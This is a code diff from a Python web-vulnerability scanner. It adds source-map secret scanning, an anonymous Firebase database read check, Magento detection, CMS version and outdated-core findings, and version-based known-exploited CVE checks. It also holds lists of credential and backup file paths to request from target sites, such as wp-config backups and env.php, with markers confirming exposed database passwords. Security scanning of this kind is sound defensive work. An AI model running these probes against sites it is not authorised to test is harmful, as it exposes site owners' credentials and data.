@@ -10305,6 +11970,38 @@ def scan_js_secrets(domain):
 
     result["sources"]["js_files"] = len(result["js_files"])
 
+    # ── Step 2b: source maps. Their sourcesContent is the original code. ──
+    result["source_maps"] = []
+
+    def fetch_map(mu):
+        try:
+            r = requests.get(mu, timeout=9, verify=False, headers=UA)
+            if r.status_code != 200 or len(r.content) > 25_000_000:
+                return None
+            data = r.json()
+        except Exception:
+            return None
+        if not isinstance(data, dict) or "mappings" not in data:
+            return None
+        files = [s for s in (data.get("sources") or []) if isinstance(s, str)]
+        content = data.get("sourcesContent") or []
+        joined = "\n".join(c for c in content if isinstance(c, str))[:3_000_000]
+        return {"url": mu, "files": len(files),
+                "original_paths": [f for f in files if "node_modules" not in f][:25],
+                "has_source": bool(joined), "_text": joined}
+
+    if map_urls:
+        with concurrent.futures.ThreadPoolExecutor(max_workers=6) as ex:
+            for m in ex.map(fetch_map, sorted(map_urls)[:15]):
+                if not m:
+                    continue
+                if m["_text"]:
+                    sources.append((f"(source map) {m['url'].split('/')[-1][:60]}", m.pop("_text")))
+                else:
+                    m.pop("_text", None)
+                result["source_maps"].append(m)
+        result["sources"]["source_maps"] = len(result["source_maps"])
+
     # ── Step 3: scan every collected source ─────────────────────────────────
     def scan_text(label, content):
         for pattern, secret_type, severity in SECRET_PATTERNS:
@@ -10324,6 +12021,8 @@ def scan_js_secrets(domain):
                 value = (value or "").strip()
                 if not _plausible_secret(value, secret_type):
                     continue
+                if secret_type == "Internal URL" and f"//{domain}" in value:
+                    continue          # the site's own address (a target on a private IP)
                 start = content.rfind('\n', 0, match.start()) + 1
                 end = content.find('\n', match.end())
                 line = content[start:end if end > 0 else start + 160].strip()[:160]
@@ -10350,12 +12049,69 @@ def scan_js_secrets(domain):
             seen.add(key)
             unique.append(s)
 
+    # ── Step 4: Firebase Realtime Databases the code talks to: are they open? ──
+    fb_hosts = set()
+    for _lbl, text in sources:
+        for m in _re.finditer(r'https?://([a-z0-9\-]{3,80}(?:\.firebaseio\.com|-default-rtdb\.[a-z0-9\-]+\.firebasedatabase\.app))', text, _re.I):
+            fb_hosts.add(m.group(1).lower())
+    result["firebase"] = []
+    if fb_hosts:
+        with concurrent.futures.ThreadPoolExecutor(max_workers=5) as ex:
+            for fb in ex.map(_firebase_rtdb_check, sorted(fb_hosts)[:10]):
+                result["firebase"].append(fb)
+                if fb["state"] == "open":
+                    unique.append({"type": "Firebase Realtime DB readable without auth",
+                                   "severity": "critical" if fb["keys"] else "medium",
+                                   "value": fb["url"], "file": "(live check)",
+                                   "line": ("top-level keys: " + ", ".join(fb["keys"][:12])) if fb["keys"]
+                                           else "database answers anonymously but is empty"})
+
+    if any(s["type"] in ("Google API Key", "Firebase API Key") for s in unique):
+        result["note"] = ("Google and Firebase browser keys are public by design and shown as info. "
+                          "One only matters if it works on a paid API it was not restricted from.")
+
     result["secrets"] = sorted(
         unique,
         key=lambda x: {"critical": 0, "high": 1, "medium": 2, "low": 3}.get(x["severity"], 4)
     )
     result["total"] = len(result["secrets"])
     return result
+
+
+def _firebase_rtdb_check(host):
+    """
+    Is a Firebase Realtime Database readable anonymously?
+
+    GET /.json?shallow=true is the standard check: it returns only the
+    top-level keys (never the data under them), "Permission denied" when rules
+    are locked, and an error when the database does not exist. Read-only:
+    nothing is ever written.
+    """
+    out = {"host": host, "url": f"https://{host}/.json", "state": "unknown", "keys": []}
+    if not HAS_REQUESTS:
+        return out
+    try:
+        r = requests.get(f"https://{host}/.json?shallow=true", timeout=8,
+                         headers={"User-Agent": DEFAULT_UA})
+    except Exception:
+        out["state"] = "unreachable"
+        return out
+    txt = (r.text or "")[:2000]
+    if r.status_code in (401, 403) or "Permission denied" in txt:
+        out["state"] = "locked"
+    elif r.status_code == 404 or "Firebase error" in txt or "does not exist" in txt:
+        out["state"] = "missing"
+    elif r.status_code == 423 or "deactivated" in txt.lower():
+        out["state"] = "deactivated"
+    elif r.status_code == 200:
+        try:
+            data = r.json()
+        except Exception:
+            data = "x"
+        if data is None or isinstance(data, dict):
+            out["state"] = "open"
+            out["keys"] = sorted(str(k) for k in (data or {}).keys())[:50]
+    return out
 
 
 # ═══════════════════════════════════════════════════════════════════
@@ -11250,7 +13006,7 @@ def scan_api_fuzzer(domain):
 
 
 # ═══════════════════════════════════════════════════════════════
-# MODULE: CMS DEEP SCAN (WordPress / Joomla / Drupal)
+# MODULE: CMS DEEP SCAN (WordPress / Joomla / Drupal / PrestaShop / Magento)
 # ═══════════════════════════════════════════════════════════════
 # Detect the CMS first, then run only that CMS's checks. Firing WordPress
 # probes at a Drupal site is noise in the report and wasted requests at the
@@ -11263,7 +13019,7 @@ def scan_api_fuzzer(domain):
 
 # Proper display names: .title() turns "wordpress" into "Wordpress".
 _CMS_NAMES = {"wordpress": "WordPress", "joomla": "Joomla", "drupal": "Drupal",
-              "prestashop": "PrestaShop"}
+              "prestashop": "PrestaShop", "magento": "Magento"}
 
 
 def _cms_name(cms):
@@ -11271,19 +13027,23 @@ def _cms_name(cms):
 
 
 _CMS_UA = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-                         "(KHTML, like Gecko) Chrome/125.0.0.0 Safari/525.36",
+                         "(KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36",
            "Accept": "*/*"}
 
 
-def _cms_get(domain, path, timeout=8, allow_redirects=True):
+def _cms_get(domain, path, timeout=8, allow_redirects=True, method="GET", data=None,
+             headers=None):
     """Fetch a path over https then http. Returns a response or None."""
     if not HAS_REQUESTS:
         return None
+    h = dict(_CMS_UA)
+    if headers:
+        h.update(headers)
     for scheme in ("https", "http"):
         try:
-            return requests.get(f"{scheme}://{domain}{path}", headers=_CMS_UA,
-                                timeout=timeout, verify=False,
-                                allow_redirects=allow_redirects)
+            return requests.request(method, f"{scheme}://{domain}{path}", headers=h,
+                                    data=data, timeout=timeout, verify=False,
+                                    allow_redirects=allow_redirects)
         except Exception:
             continue
     return None
@@ -11324,14 +13084,36 @@ _CMS_SIGNALS = {
         (2, "body", r'/modules/blockcart/', "blockcart module (1.6)"),
         (1, "body", r'/img/p/\d', "PrestaShop product image path"),
     ],
+    "magento": [
+        (3, "body", r'/static/(?:version\d{6,}/)?frontend/[A-Z][\w]+/[\w-]+/', "Magento 2 static theme path"),
+        (3, "body", r'data-mage-init=|"Magento_[A-Z]\w+/js/', "Magento 2 RequireJS module"),
+        (3, "header", r'set-cookie:[^\n]*\b(?:mage-cache-sessid|mage-cache-storage)', "Magento cache cookie"),
+        (2, "body", r'Mage\.Cookies|/skin/frontend/', "Magento 1 markup"),
+        (2, "header", r'x-magento-(?:cache|tags|vary)', "X-Magento header"),
+    ],
 }
 
-# Where each CMS states its version, and how to read it.
+# When the homepage alone says nothing (a static landing page, a splash), the
+# CMS's own login page usually still answers. Each entry is (path, markers that
+# must ALL be present, label). Only checked when the homepage scored below 3.
+_CMS_LOGIN_FALLBACKS = {
+    "wordpress": ("/wp-login.php", (b"wp-submit", b"user_login"), "wp-login.php form"),
+    "joomla": ("/administrator/", (b"com_login", b"task"), "Joomla administrator login"),
+    "drupal": ("/user/login", (b"user-login-form", b"form_id"), "Drupal user login form"),
+    "magento": ("/customer/account/login/", (b"form-key", b"login[username]"), "Magento customer login"),
+}
+
+# Where each CMS states its version, and how to read it. Every source except
+# the already-fetched homepage passes the catch-all and soft-404 checks, and
+# must also carry the product token, so a catch-all page saying "Version 2.1"
+# cannot become the WordPress version.
 _CMS_VERSION_SOURCES = {
     "wordpress": [
         ("/", r'<meta[^>]+name=["\']generator["\'][^>]+content=["\']\s*WordPress\s+([\d.]+)'),
+        # core assets carry the core version; jquery and plugin assets do not
+        ("/", r'/wp-includes/(?:js/wp-emoji-release|css/dist/block-library/style|css/dashicons)'
+              r'[^"\'\s]*\?ver=(\d+\.\d+(?:\.\d+)?)'),
         ("/feed/", r'<generator>https?://wordpress\.org/\?v=([\d.]+)'),
-        ("/readme.html", r'[Vv]ersion\s+([\d.]+)'),
     ],
     "joomla": [
         ("/administrator/manifests/files/joomla.xml", r'<version>\s*([\d.]+)\s*</version>'),
@@ -11339,90 +13121,107 @@ _CMS_VERSION_SOURCES = {
         ("/", r'<meta[^>]+name=["\']generator["\'][^>]+content=["\']\s*Joomla[^"\']*?([\d.]+)'),
     ],
     "drupal": [
+        # Drupal 8+ stamps core library assets with ?v=<core version>
+        ("/", r'/core/(?:misc|assets/vendor/[\w.-]+|modules/[\w]+/js)/[^"\'\s?]+\?v=(\d+\.\d+\.\d+)'),
         ("/CHANGELOG.txt", r'Drupal\s+([\d.]+),'),
         ("/core/CHANGELOG.txt", r'Drupal\s+([\d.]+),'),
         ("/", r'<meta[^>]+name=["\']generator["\'][^>]+content=["\']\s*Drupal\s+([\d.]+)'),
     ],
     "prestashop": [
-        # the front office stamps ?version= on its theme and module assets
-        ("/", r'/(?:themes|modules)/[^"\'\s]+\?version=([\d]+\.[\d.]+)'),
         ("/docs/CHANGELOG.txt", r'(?:^|\n)\s*v?([\d]+\.[\d]+\.[\d]+(?:\.[\d]+)?)'),
+    ],
+    "magento": [
+        # Magento 2 answers this with "Magento/2.4 (Community)"
+        ("/magento_version", r'^Magento/(\d+\.\d+)'),
     ],
 }
 
-# CMS-specific paths worth probing once the CMS is known. Kept to things that
-# are genuinely sensitive when exposed, rather than a plugin brute-force list:
-# individual plugin CVEs already live in the vulnerability playbook.
+# Token a version source must contain to count (catch-all pages rarely do).
+_CMS_VERSION_TOKEN = {
+    "/feed/": b"wordpress.org",
+    "/administrator/manifests/files/joomla.xml": b"<extension",
+    "/language/en-GB/en-GB.xml": b"<metafile",
+    "/CHANGELOG.txt": b"Drupal",
+    "/core/CHANGELOG.txt": b"Drupal",
+    "/docs/CHANGELOG.txt": b"PrestaShop",
+    "/magento_version": b"Magento/",
+}
+
+# CMS-specific paths worth probing once the CMS is known.
+#   kind "file": counts only on 200, with its markers if it has any, and never
+#                as rendered HTML. A 401/403 on a file proves nothing: WAFs and
+#                htaccess rules block *.bak, ~ and .swp whether or not the file
+#                exists, so a 403 there was reported as a high finding on stock
+#                installs.
+#   kind "dir":  a listing has to actually be a listing.
+#   kind "page": an HTML page; 401/403 is kept, at info, as "exists but blocked".
 _CMS_PATHS = {
     "wordpress": [
-        ("/wp-config.php.bak", "wp-config backup", "critical"),
-        ("/wp-config.php~", "wp-config backup (~)", "critical"),
-        ("/wp-config.php.save", "wp-config backup (.save)", "critical"),
-        ("/.wp-config.php.swp", "wp-config vim swap", "critical"),
-        ("/wp-content/debug.log", "WordPress debug log", "high"),
-        ("/wp-content/backup-db/", "database backup directory", "critical"),
-        ("/wp-content/uploads/", "uploads directory listing", "medium"),
-        ("/wp-content/plugins/", "plugins directory listing", "medium"),
-        ("/wp-admin/install.php", "installer reachable", "critical"),
-        ("/wp-admin/setup-config.php", "setup wizard reachable", "critical"),
-        ("/wp-admin/maint/repair.php", "database repair page", "high"),
-        ("/wp-app.log", "WordPress app log", "medium"),
-        ("/wp-cli.yml", "WP-CLI config", "medium"),
-        ("/xmlrpc.php", "XML-RPC enabled", "low"),
+        ("/wp-config.php.bak", "wp-config backup", "critical", "file"),
+        ("/wp-config.php~", "wp-config backup (~)", "critical", "file"),
+        ("/wp-config.php.save", "wp-config backup (.save)", "critical", "file"),
+        ("/wp-config.php.old", "wp-config backup (.old)", "critical", "file"),
+        ("/.wp-config.php.swp", "wp-config vim swap", "critical", "file"),
+        ("/wp-content/debug.log", "WordPress debug log", "high", "file"),
+        ("/wp-content/backup-db/", "database backup directory listing", "critical", "dir"),
+        ("/wp-content/uploads/", "uploads directory listing", "medium", "dir"),
+        ("/wp-content/plugins/", "plugins directory listing", "medium", "dir"),
+        ("/wp-admin/install.php", "installer reachable", "critical", "page"),
+        ("/wp-admin/setup-config.php", "setup wizard reachable", "critical", "page"),
+        ("/wp-admin/maint/repair.php", "database repair page enabled", "high", "page"),
+        ("/wp-cli.yml", "WP-CLI config", "medium", "file"),
     ],
     "joomla": [
-        ("/configuration.php.bak", "Joomla configuration backup", "critical"),
-        ("/configuration.php~", "Joomla configuration backup (~)", "critical"),
-        ("/configuration.php.old", "Joomla configuration backup (.old)", "critical"),
-        ("/administrator/", "administrator panel", "medium"),
-        ("/administrator/logs/error.php", "administrator error log", "high"),
-        ("/logs/error.php", "error log", "high"),
-        ("/installation/", "installer still present", "critical"),
-        ("/administrator/manifests/files/joomla.xml", "version manifest", "low"),
-        ("/htaccess.txt", "default htaccess template", "low"),
-        ("/web.config.txt", "default web.config template", "low"),
+        ("/configuration.php.bak", "Joomla configuration backup", "critical", "file"),
+        ("/configuration.php~", "Joomla configuration backup (~)", "critical", "file"),
+        ("/configuration.php.old", "Joomla configuration backup (.old)", "critical", "file"),
+        ("/administrator/logs/error.php", "administrator error log", "high", "file"),
+        ("/logs/error.php", "error log", "high", "file"),
+        ("/installation/", "installer still present", "critical", "page"),
+        ("/administrator/", "administrator login reachable", "info", "page"),
     ],
     "drupal": [
-        ("/sites/default/settings.php.bak", "settings.php backup", "critical"),
-        ("/sites/default/settings.php~", "settings.php backup (~)", "critical"),
-        ("/sites/default/files/.ht.sqlite", "SQLite database", "critical"),
-        ("/core/install.php", "installer reachable", "critical"),
-        ("/install.php", "installer reachable", "critical"),
-        ("/update.php", "update script reachable", "high"),
-        ("/CHANGELOG.txt", "version changelog", "low"),
-        ("/sites/default/files/", "files directory listing", "medium"),
-        ("/user/register", "open registration", "low"),
-        ("/admin", "admin area", "low"),
+        ("/sites/default/settings.php.bak", "settings.php backup", "critical", "file"),
+        ("/sites/default/settings.php~", "settings.php backup (~)", "critical", "file"),
+        ("/sites/default/files/.ht.sqlite", "SQLite database", "critical", "file"),
+        ("/core/install.php", "installer reachable", "critical", "page"),
+        ("/install.php", "installer reachable", "critical", "page"),
+        ("/update.php", "update script reachable without login", "high", "page"),
+        ("/sites/default/files/", "files directory listing", "medium", "dir"),
+        ("/user/register", "open self-registration", "low", "page"),
     ],
     "prestashop": [
         # 1.7 and later keep database credentials here; 1.6 used config/
-        ("/app/config/parameters.php",     "parameters.php (database credentials)", "critical"),
-        ("/app/config/parameters.yml",     "parameters.yml (database credentials)", "critical"),
-        ("/config/settings.inc.php.bak",   "settings.inc.php backup",               "critical"),
-        ("/config/settings.old.php",       "old settings file",                     "critical"),
-        ("/install/",                      "installer still present",               "critical"),
-        ("/admin/",                        "default admin directory not renamed",   "high"),
-        ("/var/logs/",                     "application log directory",             "high"),
-        ("/modules/",                      "modules directory listing",             "medium"),
-        ("/docs/CHANGELOG.txt",            "version changelog",                     "low"),
-        ("/robots.txt",                    "robots.txt reveals the admin path",     "low"),
+        ("/app/config/parameters.php",     "parameters.php (database credentials)", "critical", "file"),
+        ("/app/config/parameters.yml",     "parameters.yml (database credentials)", "critical", "file"),
+        ("/config/settings.inc.php.bak",   "settings.inc.php backup",               "critical", "file"),
+        ("/config/settings.old.php",       "old settings file",                     "critical", "file"),
+        ("/install/",                      "installer still present",               "critical", "page"),
+        ("/admin/",                        "default admin directory not renamed",   "high", "page"),
+        ("/var/logs/",                     "application log directory listing",     "high", "dir"),
+        ("/modules/",                      "modules directory listing",             "medium", "dir"),
+        ("/docs/CHANGELOG.txt",            "version changelog",                     "low", "file"),
+    ],
+    "magento": [
+        ("/app/etc/env.php",               "env.php (database credentials, crypt key)", "critical", "file"),
+        ("/app/etc/local.xml",             "local.xml (Magento 1 credentials)",     "critical", "file"),
+        ("/app/etc/env.php.bak",           "env.php backup",                        "critical", "file"),
+        ("/var/log/system.log",            "system log",                            "high", "file"),
+        ("/var/log/exception.log",         "exception log",                         "high", "file"),
+        ("/var/export/",                   "export directory listing",              "high", "dir"),
+        ("/var/backups/",                  "backups directory listing",             "critical", "dir"),
+        ("/downloader/",                   "Magento Connect Manager (Magento 1)",   "high", "page"),
+        ("/admin",                         "default admin path not changed",        "medium", "page"),
     ],
 }
 
-# Markers proving a probed CMS path really is what it claims, so an HTML error
-# page or a catch-all cannot stand in for it.
 # Proof that a feature is NOT exposed, even though the path answers 200.
 #
 # This exists because a real WordPress answers 200 on /wp-admin/install.php
 # with "You appear to have already installed WordPress", and 200 on
 # maint/repair.php with "please add the following line to your wp-config" --
 # meaning repair is switched off. Both read as reachable installers to a check
-# that only looks at the status code, and both were reported, one as critical,
-# against a stock install with nothing wrong with it.
-#
-# A positive marker cannot settle this: the "already installed" page contains
-# the same words ("WordPress", "wp-admin") as the live installer. What
-# separates them is the refusal message, so these are matched to REJECT.
+# that only looks at the status code.
 _CMS_PATH_ANTI_MARKERS = {
     "/wp-admin/install.php": [
         b"already installed", b"Already Installed",
@@ -11435,48 +13234,84 @@ _CMS_PATH_ANTI_MARKERS = {
         b"WP_ALLOW_REPAIR", b"allow use of this page",
         b"please add the following line",
     ],
-    # Drupal and Joomla refuse the same way once set up
     "/core/install.php": [b"already installed", b"Drupal already installed"],
     "/install.php": [b"already installed"],
-    "/update.php": [b"access denied", b"Access denied", b"update.php?op=login"],
+    "/update.php": [b"access denied", b"Access denied", b"update.php?op=login",
+                    b"user-login-form"],
     "/installation/": [b"already installed", b"Joomla! is already installed"],
     "/install/": [b"already installed", b"PrestaShop is already installed",
                   b"delete the install"],
-    "/robots.txt": [b"<html", b"<!DOCTYPE"],
+    "/user/register": [b"Access denied", b"only administrators"],
 }
 
+# Positive proof. A plain list = any one marker is enough. A tuple inside the
+# list = all of its markers must be present.
 _CMS_PATH_MARKERS = {
-    "/wp-config.php.bak": [b"DB_NAME", b"DB_PASSWORD", b"<?php"],
-    "/wp-config.php~": [b"DB_NAME", b"DB_PASSWORD", b"<?php"],
-    "/wp-config.php.save": [b"DB_NAME", b"DB_PASSWORD", b"<?php"],
-    "/.wp-config.php.swp": [b"DB_NAME", b"DB_PASSWORD"],
-    "/wp-content/debug.log": [b"PHP ", b"Warning", b"Notice", b"Fatal", b"Stack trace"],
-    "/wp-admin/install.php": [b"WordPress", b"wp-admin"],
-    "/wp-admin/setup-config.php": [b"wp-config", b"database"],
+    "/wp-config.php.bak": [b"DB_NAME", b"DB_PASSWORD"],
+    "/wp-config.php~": [b"DB_NAME", b"DB_PASSWORD"],
+    "/wp-config.php.save": [b"DB_NAME", b"DB_PASSWORD"],
+    "/wp-config.php.old": [b"DB_NAME", b"DB_PASSWORD"],
+    # a vim swap file starts with b0VIM; the config words alone could be prose
+    "/.wp-config.php.swp": [(b"b0VIM", b"DB_NAME"), (b"b0VIM", b"DB_PASSWORD")],
+    "/wp-content/debug.log": [b"PHP Warning", b"PHP Notice", b"PHP Fatal", b"PHP Deprecated",
+                              b"Stack trace"],
+    "/wp-admin/install.php": [(b"WordPress", b"weblog_title")],
+    "/wp-admin/setup-config.php": [(b"wp-config", b"dbname")],
+    "/wp-admin/maint/repair.php": [(b"repair", b"WordPress")],
     "/wp-cli.yml": [b"path:", b"url:", b"user:"],
-    "/configuration.php.bak": [b"JConfig", b"<?php", b"public $"],
-    "/configuration.php~": [b"JConfig", b"<?php", b"public $"],
-    "/configuration.php.old": [b"JConfig", b"<?php", b"public $"],
-    "/administrator/manifests/files/joomla.xml": [b"<version>", b"<extension"],
-    "/sites/default/settings.php.bak": [b"$databases", b"<?php", b"drupal"],
-    "/sites/default/settings.php~": [b"$databases", b"<?php", b"drupal"],
-    "/CHANGELOG.txt": [b"Drupal"],
-    "/core/install.php": [b"Drupal", b"install"],
-    "/app/config/parameters.php":   [b"database_password", b"database_user", b"database_prefix"],
-    "/app/config/parameters.yml":   [b"database_password", b"database_user", b"database_prefix"],
-    "/config/settings.inc.php.bak": [b"_DB_PASSWD_", b"_DB_NAME_", b"_DB_USER_"],
-    "/config/settings.old.php":     [b"_DB_PASSWD_", b"_DB_NAME_", b"_DB_USER_"],
+    "/configuration.php.bak": [(b"JConfig", b"public $")],
+    "/configuration.php~": [(b"JConfig", b"public $")],
+    "/configuration.php.old": [(b"JConfig", b"public $")],
+    "/administrator/logs/error.php": [b"#Fields:", b"#Software: Joomla"],
+    "/logs/error.php": [b"#Fields:", b"#Software: Joomla"],
+    "/installation/": [(b"Joomla", b"install")],
+    "/administrator/": [b"com_login", b"mod-login-username"],
+    "/sites/default/settings.php.bak": [(b"$databases", b"<?php")],
+    "/sites/default/settings.php~": [(b"$databases", b"<?php")],
+    "/sites/default/files/.ht.sqlite": [b"SQLite format 3"],
+    "/core/install.php": [(b"Drupal", b"install")],
+    "/install.php": [(b"Drupal", b"install")],
+    "/update.php": [(b"Drupal", b"update")],
+    "/user/register": [b"user-register-form"],
+    "/app/config/parameters.php":   [b"database_password", b"database_user"],
+    "/app/config/parameters.yml":   [b"database_password", b"database_user"],
+    "/config/settings.inc.php.bak": [b"_DB_PASSWD_", b"_DB_NAME_"],
+    "/config/settings.old.php":     [b"_DB_PASSWD_", b"_DB_NAME_"],
+    "/install/":                    [(b"PrestaShop", b"install")],
+    "/admin/":                      [(b"PrestaShop", b"passwd"), (b"PrestaShop", b"AdminLogin")],
     "/docs/CHANGELOG.txt":          [b"PrestaShop"],
-    "/var/logs/":                   [b".log", b"Index of"],
+    "/app/etc/env.php":             [(b"'crypt'", b"'db'"), (b"'crypt'", b"'key'")],
+    "/app/etc/local.xml":           [(b"<config", b"<crypt>")],
+    "/app/etc/env.php.bak":         [(b"'crypt'", b"'db'")],
+    "/var/log/system.log":          [b"main.ERROR", b"main.CRITICAL", b"main.INFO", b"ERR (3)"],
+    "/var/log/exception.log":       [b"main.CRITICAL", b"Exception"],
+    "/downloader/":                 [b"Magento Connect", b"Magento Downloader"],
+    "/admin":                       [(b"Magento", b"login[username]"), (b"Magento", b"form_key")],
 }
 
 _DIRLIST_MARKERS = (b"Index of /", b"<title>Index of", b"Parent Directory",
                     b"[To Parent Directory]")
 
 
-def _cms_detect(domain):
+def _markers_ok(content, markers):
+    """True if any marker (or any all-of tuple of markers) is in content."""
+    for m in markers:
+        if isinstance(m, tuple):
+            if all(x in content for x in m):
+                return True
+        elif m in content:
+            return True
+    return False
+
+
+def _cms_detect(domain, home=None, base_sigs=None):
     """
-    Identify the CMS from the homepage, scoring weighted signals.
+    Identify the CMS, scoring weighted signals from the homepage.
+
+    `home` is an already-fetched homepage response, so detection, platform
+    fingerprinting, version reading and WordPress enumeration share one
+    request. When the homepage scores below 3 (a static landing page, a
+    splash), each CMS's own login page is tried as a fallback.
 
     Returns {cms, confidence, score, signals, candidates}. A score below 3 is
     reported as unidentified rather than guessed at: a wrong CMS sends the
@@ -11484,7 +13319,7 @@ def _cms_detect(domain):
     """
     out = {"cms": None, "confidence": "none", "score": 0, "signals": [],
            "candidates": {}, "error": None}
-    r = _cms_get(domain, "/")
+    r = home if home is not None else _cms_get(domain, "/")
     if r is None:
         out["error"] = "homepage unreachable"
         return out
@@ -11494,96 +13329,312 @@ def _cms_detect(domain):
         body = ""
     headers = "\n".join(f"{k}: {v}" for k, v in r.headers.items()).lower()
 
-    import re as _re
     scores, hits = {}, {}
     for cms, sigs in _CMS_SIGNALS.items():
         total, found = 0, []
         for weight, where, pattern, label in sigs:
             hay = headers if where == "header" else body
-            if _re.search(pattern, hay, _re.I):
+            if re.search(pattern, hay, re.I):
                 total += weight
                 found.append(f"{label} ({where})")
         if total:
             scores[cms] = total
             hits[cms] = found
+
+    if not scores or max(scores.values()) < 3:
+        def _try(item):
+            cms, (path, need, label) = item
+            rr = _cms_get(domain, path, timeout=7)
+            if rr is None or rr.status_code != 200:
+                return None
+            if base_sigs and _is_catchall(rr, base_sigs, path):
+                return None
+            content = rr.content or b""
+            if all(n in content for n in need):
+                return cms, label
+            return None
+        with concurrent.futures.ThreadPoolExecutor(max_workers=4) as ex:
+            for res in ex.map(_try, _CMS_LOGIN_FALLBACKS.items()):
+                if res:
+                    cms, label = res
+                    scores[cms] = scores.get(cms, 0) + 3
+                    hits.setdefault(cms, []).append(f"{label} (fallback)")
+
     out["candidates"] = scores
     if not scores:
         return out
-
     best = max(scores, key=lambda k: scores[k])
     out["score"] = scores[best]
     out["signals"] = hits[best]
-    # 3+ means at least one conclusive signal, or several weaker ones agreeing.
     if scores[best] >= 3:
         out["cms"] = best
         out["confidence"] = "high" if scores[best] >= 5 else "medium"
     return out
 
 
-def _cms_version(domain, cms):
+def _cms_version(domain, cms, home=None, base_sigs=None):
     """Read the CMS version from wherever it states it."""
-    import re as _re
-    for path, pattern in _CMS_VERSION_SOURCES.get(cms, []):
-        r = _cms_get(domain, path, timeout=7)
-        if r is None or r.status_code != 200:
-            continue
+    home_text = None
+    if home is not None:
         try:
-            txt = r.text or ""
+            home_text = home.text or ""
         except Exception:
-            continue
-        m = _re.search(pattern, txt, _re.I)
+            home_text = ""
+    for path, pattern in _CMS_VERSION_SOURCES.get(cms, []):
+        if path == "/" and home_text is not None:
+            txt = home_text
+        else:
+            r = _cms_get(domain, path, timeout=7)
+            if r is None or r.status_code != 200:
+                continue
+            if path != "/":
+                if base_sigs and _is_catchall(r, base_sigs, path):
+                    continue
+                if _looks_soft_404(r):
+                    continue
+                token = _CMS_VERSION_TOKEN.get(path)
+                if token and token not in (r.content or b""):
+                    continue
+            try:
+                txt = r.text or ""
+            except Exception:
+                continue
+        m = re.search(pattern, txt, re.I | re.M)
         if m:
-            return {"version": m.group(1), "source": path}
+            return {"version": m.group(1).rstrip("."), "source": path}
     return {"version": None, "source": None}
 
 
-def _cms_enumerate_wordpress(domain, findings):
-    """Users, plugins and themes, from what WordPress already publishes."""
-    import re as _re
-    out = {"users": [], "plugins": [], "themes": []}
+# ── latest release, from the vendor's own public API (no contact with the target)
+_CMS_LATEST_CACHE = {}
 
-    # Users via the REST API. This is WordPress's own public endpoint, not a
-    # brute force, and it is the usual way author names leak.
-    r = _cms_get(domain, "/wp-json/wp/v2/users")
-    if r is not None and r.status_code == 200 and "json" in (r.headers.get("Content-Type") or "").lower():
+
+def _cms_latest(cms):
+    """Latest stable release of a CMS, or None. Cached for the process."""
+    if cms in _CMS_LATEST_CACHE:
+        return _CMS_LATEST_CACHE[cms]
+    latest = None
+    try:
+        if cms == "wordpress":
+            r = req("https://api.wordpress.org/core/version-check/1.7/", timeout=8)
+            if r is not None and r.status_code == 200:
+                offers = (r.json() or {}).get("offers") or []
+                if offers:
+                    latest = offers[0].get("current") or offers[0].get("version")
+        elif cms == "drupal":
+            r = req("https://updates.drupal.org/release-history/drupal/current", timeout=8)
+            if r is not None and r.status_code == 200:
+                m = re.search(r'<release>.*?<version>(\d+\.\d+\.\d+)</version>', r.text, re.S)
+                latest = m.group(1) if m else None
+    except Exception:
+        latest = None
+    _CMS_LATEST_CACHE[cms] = latest
+    return latest
+
+
+def _outdated_finding(cms, version, latest):
+    """A finding when the core is behind the latest release, else None."""
+    if not version or not latest or _vcmp(version, latest) is None:
+        return None
+    if _vcmp(version, latest) >= 0:
+        return None
+    pv, pl = _vparse(version), _vparse(latest)
+    major_gap = pl[0] - pv[0]
+    minor_gap = (pl[1] - pv[1]) if major_gap == 0 else None
+    behind = (f"{major_gap} major release(s)" if major_gap
+              else f"{minor_gap} minor release(s)" if minor_gap
+              else "patch release(s)")
+    sev = "medium" if major_gap or (minor_gap or 0) >= 2 else "low"
+    return {
+        "name": f"{_cms_name(cms)} core is outdated",
+        "severity": sev, "path": "",
+        "detail": f"{_cms_name(cms)} {version} is {behind} behind {latest}.",
+        "confidence": "version-inference",
+    }
+
+
+# ── Joomla CVE-2023-23752 (CISA KEV): improper access check in the web API ──
+# Detection only: the version is read from the manifest, and the presence of
+# the API is checked with a request that does NOT use the bypass parameter.
+def _joomla_kev_checks(domain, version, findings):
+    if not version or _vcmp(version, "4.0.0") is None:
+        return
+    if _vcmp(version, "4.0.0") >= 0 and _vcmp(version, "4.2.7") <= 0:
+        r = _cms_get(domain, "/api/index.php/v1/config/application", timeout=7,
+                     allow_redirects=False)
+        api = bool(r is not None and r.status_code in (401, 403)
+                   and "json" in (r.headers.get("Content-Type") or "").lower())
+        findings.append({
+            "name": "Joomla web API improper access check (CVE-2023-23752)",
+            "severity": "high", "path": "/api/index.php/v1/config/application",
+            "detail": (f"Joomla {version} is in the affected range 4.0.0 to 4.2.7. "
+                       + ("The web API answers and asks for credentials, so the "
+                          "endpoint the bypass targets is reachable. "
+                          if api else "")
+                       + "Fixed in 4.2.8. Listed in CISA KEV."),
+            "cve": "CVE-2023-23752",
+            "confidence": "version-inference",
+        })
+
+
+def _wordpress_kev_checks(version, findings):
+    """
+    wp2shell (July 2026, CISA KEV): CVE-2026-63030 (REST batch-route confusion,
+    introduced in 6.9) chained with CVE-2026-60137 (WP_Query author__not_in SQL
+    injection) gives unauthenticated RCE on 6.9.0-6.9.4 and 7.0.0-7.0.1; 6.8.0-
+    6.8.5 has the SQL injection alone. Fixed in 6.8.6, 6.9.5 and 7.0.2.
+    Version comparison only.
+    """
+    if not version or _vcmp(version, "6.8.0") is None:
+        return
+    v = version
+
+    def between(lo, hi_excl):
+        return _vcmp(v, lo) >= 0 and _vcmp(v, hi_excl) < 0
+    if between("6.9.0", "6.9.5") or between("7.0.0", "7.0.2"):
+        findings.append({
+            "name": "wp2shell: WordPress core pre-auth RCE chain (CVE-2026-63030 + CVE-2026-60137)",
+            "severity": "critical", "path": "/wp-json/batch/v1", "cve": "CVE-2026-63030",
+            "detail": (f"WordPress {v} is in the affected range (6.9.0-6.9.4, 7.0.0-7.0.1). The REST "
+                       f"batch-route confusion plus the author__not_in SQL injection give "
+                       f"unauthenticated code execution; both are on CISA KEV with public exploits. "
+                       f"Fixed in 6.9.5 and 7.0.2 (forced auto-update)."),
+            "confidence": "version-inference",
+        })
+    elif between("6.8.0", "6.8.6"):
+        findings.append({
+            "name": "WordPress core SQL injection (CVE-2026-60137)",
